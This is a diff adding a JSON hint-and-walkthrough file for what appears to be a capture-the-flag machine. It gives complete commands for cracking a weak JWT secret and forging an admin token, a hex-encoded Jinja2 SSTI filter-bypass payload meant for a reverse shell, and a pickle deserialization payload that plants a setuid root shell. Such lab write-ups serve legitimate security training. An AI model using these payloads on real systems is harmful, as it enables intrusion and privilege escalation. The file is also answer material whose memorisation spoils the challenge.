@@ -1,0 +1,80 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "find the API port (8000)",
+      "cmd": "nmap -sT -p- TARGET"
+    },
+    {
+      "name": "curl",
+      "use": "get a guest token from the API",
+      "cmd": "curl -s -X POST http://TARGET:8000/api/login -H 'content-type: application/json' -d '{\"username\":\"guest\",\"password\":\"guest\"}'"
+    },
+    {
+      "name": "hashcat",
+      "use": "crack the JWT signing secret",
+      "cmd": "hashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt"
+    },
+    {
+      "name": "python3 (PyJWT)",
+      "use": "forge an admin token once you know the secret",
+      "cmd": "python3 -c \"import jwt;print(jwt.encode({'role':'admin','user':'guest'},'SECRET',algorithm='HS256'))\""
+    },
+    {
+      "name": "curl",
+      "use": "send the SSTI payload to the admin endpoint",
+      "cmd": "curl -s -X POST http://TARGET:8000/api/admin/preview -H \"Authorization: Bearer TOKEN\" -H 'content-type: application/json' -d @payload.json"
+    }
+  ],
+  "objectives": [
+    "Forge a JWT after discovering a weak signing secret.",
+    "Achieve SSTI through a block-list filter using encoding.",
+    "Pivot to a root-owned local service via insecure deserialization."
+  ],
+  "concepts": [
+    {
+      "term": "HS256 secret",
+      "explain": "A shared key signs the token; if guessable, you can forge any claims."
+    },
+    {
+      "term": "Filter bypass",
+      "explain": "A block list checks literal text, so hex-encode forbidden characters/words."
+    },
+    {
+      "term": "pickle RCE",
+      "explain": "Python unpickling runs code via __reduce__; feeding it to a root worker is root RCE."
+    }
+  ],
+  "hints": [
+    {
+      "title": "The token",
+      "text": "Log in as guest (`guest`/`guest`) to get a JWT. Decode the payload — you want `role: admin`. The secret is a short, common word; crack it with hashcat mode 16500 or guess it."
+    },
+    {
+      "title": "Forge",
+      "text": "With the secret, mint a token with `role: admin` and call `/api/admin/preview`."
+    },
+    {
+      "title": "SSTI",
+      "text": "`{{ 7*7 }}` proves Jinja2 SSTI, but the filter blocks `__`, `import`, `popen`, `config`, `self`, `subprocess`. Encode underscores as `\\x5f` and build attribute names so the banned words never appear literally. Use `os.system` for a reverse shell (output is not returned)."
+    },
+    {
+      "title": "Root it",
+      "text": "As `render`, a worker listens on `127.0.0.1:7000` and unpickles whatever you POST to `/job`. Build a pickle whose `__reduce__` runs a command, base64 it, and send it — the worker runs as root."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Crack the secret / forge admin",
+      "body": "```\ncurl -s -X POST http://10.13.37.15:8000/api/login -H 'content-type: application/json' -d '{\"username\":\"guest\",\"password\":\"guest\"}'\n```\nTake the token and crack the HS256 secret:\n```\necho '<token>' > jwt.txt\nhashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt\n```\nIt is `chocolate`. Forge an admin token (Python):\n```\nimport jwt; print(jwt.encode({'user':'guest','role':'admin'}, 'chocolate', algorithm='HS256'))\n```"
+    },
+    {
+      "title": "SSTI through the filter",
+      "body": "`{{ 7*7 }}` returns 49. The filter blocks obvious words, so encode them. A working payload (underscores as \\x5f, no banned word literal) reaching os.system:\n```\n{{ cycler|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('get')('\\x5f\\x5fbuiltins\\x5f\\x5f')|attr('get')('\\x5f\\x5fimport\\x5f\\x5f')('os')|attr('system')('CMD') }}\n```\nSend it as the `template` field with your admin Bearer token; set `CMD` to a reverse shell to land as `render`, then read `/home/render/user.txt`."
+    },
+    {
+      "title": "Privilege escalation (pickle)",
+      "body": "From your `render` shell, build and send a pickle to the root worker:\n```\npython3 -c 'import pickle,base64,os;\\nclass E:\\n def __reduce__(self): return (os.system,(\"cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\",))\\nprint(base64.b64encode(pickle.dumps(E())).decode())' > p.b64\ncurl -s --data-binary @p.b64 http://127.0.0.1:7000/job\n/tmp/rb -p\ncat /root/root.txt\n```"
+    }
+  ]
+}
